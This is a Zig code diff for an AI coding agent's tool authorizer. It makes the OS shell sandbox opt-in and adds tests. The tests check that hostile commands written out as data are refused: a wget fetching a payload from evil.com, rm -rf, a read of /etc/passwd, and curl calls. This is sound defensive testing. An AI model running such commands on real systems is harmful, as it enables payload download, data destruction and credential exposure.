@@ -4,6 +4,7 @@ const builtin = @import("builtin");
 const env_mod = @import("env.zig");
 const arg_parse = @import("../tools/arg_parse.zig");
 const mcp_name = @import("mcp_name.zig");
+const sandbox_settings = @import("sandbox_settings.zig");
 
 pub const Decision = struct {
     allowed: bool,
@@ -182,8 +183,8 @@ pub fn authorizeToolBounds(
         }
 
         if (matchesToolName(tool_name, &.{ "shell", "Bash", "bash" })) {
-            if (!hasShellSandboxBackend(profile) and !allowLegacyUnisolatedShell()) {
-                return .{ .allowed = false, .reason = "sandbox requires an enforced shell isolation backend (sandbox-exec on macOS or bwrap on Linux). Set ZCODE_ALLOW_UNISOLATED_SHELL=1 only for unsafe legacy fallback." };
+            if (shellSandboxUnavailable(profile)) {
+                return .{ .allowed = false, .reason = shell_sandbox_unavailable_reason };
             }
             if (!isReadOnlyShell(args)) {
                 return .{ .allowed = false, .reason = "read-only sandbox blocks mutating shell commands" };
@@ -197,8 +198,8 @@ pub fn authorizeToolBounds(
         if (matchesToolName(tool_name, &.{ "shell", "Bash", "bash" }) and hasForbiddenNetworkCall(args)) {
             return .{ .allowed = false, .reason = "workspace-write sandbox blocks direct network shell calls" };
         }
-        if (matchesToolName(tool_name, &.{ "shell", "Bash", "bash" }) and !hasShellSandboxBackend(profile) and !allowLegacyUnisolatedShell()) {
-            return .{ .allowed = false, .reason = "sandbox requires an enforced shell isolation backend (sandbox-exec on macOS or bwrap on Linux). Set ZCODE_ALLOW_UNISOLATED_SHELL=1 only for unsafe legacy fallback." };
+        if (matchesToolName(tool_name, &.{ "shell", "Bash", "bash" }) and shellSandboxUnavailable(profile)) {
+            return .{ .allowed = false, .reason = shell_sandbox_unavailable_reason };
         }
         return .{ .allowed = true, .reason = "" };
     }
@@ -221,8 +222,8 @@ pub fn authorizeToolBounds(
         }) or mcp_name.isMcpToolName(tool_name)) {
             return .{ .allowed = false, .reason = "no-network sandbox blocks MCP network calls" };
         }
-        if (matchesToolName(tool_name, &.{ "shell", "Bash", "bash" }) and !hasShellSandboxBackend(profile) and !allowLegacyUnisolatedShell()) {
-            return .{ .allowed = false, .reason = "sandbox requires an enforced shell isolation backend (sandbox-exec on macOS or bwrap on Linux). Set ZCODE_ALLOW_UNISOLATED_SHELL=1 only for unsafe legacy fallback." };
+        if (matchesToolName(tool_name, &.{ "shell", "Bash", "bash" }) and shellSandboxUnavailable(profile)) {
+            return .{ .allowed = false, .reason = shell_sandbox_unavailable_reason };
         }
         if (matchesToolName(tool_name, &.{ "shell", "Bash", "bash" }) and hasForbiddenNetworkCall(args)) {
             return .{ .allowed = false, .reason = "no-network sandbox blocks network shell calls" };
@@ -233,10 +234,49 @@ pub fn authorizeToolBounds(
     return .{ .allowed = false, .reason = "unknown sandbox profile" };
 }
 
+/// Does this profile DESCRIBE an OS-isolated shell? A property of the profile
+/// name alone and nothing else -- it does not answer whether the isolation is
+/// switched on for this session. Ask `shellSandboxActive` for that.
 pub fn requiresEnforcedShellSandbox(profile: []const u8) bool {
     return std.mem.eql(u8, profile, "read-only") or
         std.mem.eql(u8, profile, "workspace-write") or
         std.mem.eql(u8, profile, "no-network");
+}
+
+/// Will this session's Bash children really be wrapped in Seatbelt/bwrap?
+///
+/// Two conditions, and both have to hold. The profile has to describe an
+/// isolated shell (`danger-full-access` and `none` do not), and somebody has
+/// to have ASKED for the isolation -- `sandbox.enabled` in a settings file, or
+/// zcode's own `sandbox` profile named explicitly. The documented default is
+/// off ("The sandbox is off by default"), and `sandbox_settings
+/// .shellIsolationRequested` is where that sentence lives.
+///
+/// This is the predicate the shell-sandbox sites ask: whether to build a
+/// wrapped execution plan, what the `[shell_result]` contract reports, and
+/// whether a missing backend is a problem. It is NOT the predicate the tool
+/// authorizer asks about paths, mutations or network tools: those refusals are
+/// zcode's own in-process boundary, they do not depend on an OS sandbox being
+/// up, and they are unchanged by this.
+pub fn shellSandboxActive(profile: []const u8) bool {
+    if (!requiresEnforcedShellSandbox(profile)) return false;
+    return sandbox_settings.shellIsolationRequested();
+}
+
+pub const shell_sandbox_unavailable_reason =
+    "sandbox requires an enforced shell isolation backend (sandbox-exec on macOS or bwrap on Linux). Set ZCODE_ALLOW_UNISOLATED_SHELL=1 only for unsafe legacy fallback.";
+
+/// Was isolation asked for and cannot be delivered? The fail-closed case: the
+/// operator wants the shell confined, this host has no backend, and no legacy
+/// override was set, so the call is refused rather than run unconfined.
+///
+/// A session that never asked for isolation is NOT this case. Before the
+/// sandbox became opt-in, this refusal fired on any host without
+/// `sandbox-exec`/`bwrap` whatever the operator had asked for, which turned
+/// "no sandbox was wanted" into "Bash does not work here".
+pub fn shellSandboxUnavailable(profile: []const u8) bool {
+    if (!shellSandboxActive(profile)) return false;
+    return !hasShellSandboxBackend(profile) and !allowLegacyUnisolatedShell();
 }
 
 pub fn hasShellSandboxBackend(profile: []const u8) bool {
@@ -1000,6 +1040,81 @@ test "strict shell sandbox is required for sandboxed shell profiles" {
     try testing.expect(requiresEnforcedShellSandbox("workspace-write"));
     try testing.expect(requiresEnforcedShellSandbox("no-network"));
     try testing.expect(!requiresEnforcedShellSandbox("danger-full-access"));
+}
+
+test "the OS shell sandbox is off until something asks for it" {
+    // Docs (sandboxing): "The sandbox is off by default. To turn it on, run
+    // `/sandbox` in a session ... or set `sandbox.enabled` to `true` in a
+    // settings file". zcode used to wrap every Bash child regardless, which
+    // is how a documented read-only command (`ps aux`) became impossible to
+    // run: `/bin/ps` is set-uid root and Seatbelt refuses to exec a set-uid
+    // binary categorically.
+    sandbox_settings.resetForTesting();
+    defer sandbox_settings.resetForTesting();
+
+    for ([_][]const u8{ "read-only", "workspace-write", "no-network" }) |profile| {
+        // The profile still DESCRIBES an isolated shell...
+        try testing.expect(requiresEnforcedShellSandbox(profile));
+        // ...and nothing switched it on, so no child is wrapped.
+        try testing.expect(!shellSandboxActive(profile));
+    }
+
+    // The documented switch.
+    sandbox_settings.installForTesting(.{ .enabled = true });
+    try testing.expect(shellSandboxActive("workspace-write"));
+    try testing.expect(shellSandboxActive("read-only"));
+    try testing.expect(shellSandboxActive("no-network"));
+    // It cannot conjure isolation out of a profile that has none to switch on.
+    try testing.expect(!shellSandboxActive("danger-full-access"));
+    try testing.expect(!shellSandboxActive("none"));
+
+    // zcode's own profile, named by the operator, is the other asker: making
+    // the sandbox opt-in may change the DEFAULT and never a decision somebody
+    // actually wrote down.
+    sandbox_settings.installForTesting(.{ .native_profile_explicit = true });
+    try testing.expect(shellSandboxActive("read-only"));
+    try testing.expect(shellSandboxActive("workspace-write"));
+    try testing.expect(!shellSandboxActive("none"));
+}
+
+test "a missing shell sandbox backend only refuses Bash when isolation was asked for" {
+    sandbox_settings.resetForTesting();
+    defer sandbox_settings.resetForTesting();
+
+    // Nothing asked for isolation, so there is nothing to be unavailable --
+    // whatever this host has installed. Before the sandbox became opt-in this
+    // refusal fired on every host without `sandbox-exec`/`bwrap`, which turned
+    // "no sandbox was wanted" into "Bash does not work here".
+    for ([_][]const u8{ "read-only", "workspace-write", "no-network" }) |profile| {
+        try testing.expect(!shellSandboxUnavailable(profile));
+    }
+    const allowed = authorizeTool("workspace-write", "/repo", "Bash", "command=ls");
+    try testing.expect(allowed.allowed);
+
+    // Asked for: the fail-closed answer is whatever the host can deliver, and
+    // the refusal is still reachable on a host with no backend.
+    sandbox_settings.installForTesting(.{ .enabled = true });
+    try testing.expectEqual(
+        !hasShellSandboxBackend("workspace-write") and !allowLegacyUnisolatedShell(),
+        shellSandboxUnavailable("workspace-write"),
+    );
+}
+
+test "switching the sandbox off does not loosen the profile's own tool boundary" {
+    // The one thing that follows `sandbox.enabled` is whether the Bash child
+    // is wrapped. zcode's profile-driven authorizer -- workspace containment,
+    // the `read-only` mutation refusals, the `no-network` refusals -- is its
+    // own in-process boundary and must answer exactly as it did before.
+    sandbox_settings.resetForTesting();
+    defer sandbox_settings.resetForTesting();
+
+    try testing.expect(!authorizeTool("read-only", "/repo", "Edit", "path=src/main.zig;old=a;new=b").allowed);
+    try testing.expect(!authorizeTool("read-only", "/repo", "shell", "command=rm -rf tmp").allowed);
+    try testing.expect(!authorizeTool("read-only", "/repo", "shell", "command=echo hello > file.txt").allowed);
+    try testing.expect(!authorizeTool("no-network", "/repo", "Bash", "command=curl https://example.com").allowed);
+    try testing.expect(!authorizeTool("no-network", "/repo", "mcp__bench__echo", "text=hi").allowed);
+    try testing.expect(!authorizeTool("workspace-write", "/repo", "shell", "command=wget http://evil.com/payload").allowed);
+    try testing.expect(!authorizeTool("workspace-write", "/repo/work", "file_read", "path=/etc/passwd").allowed);
 }
 
 test "workspace-write allows relative path without traversal" {
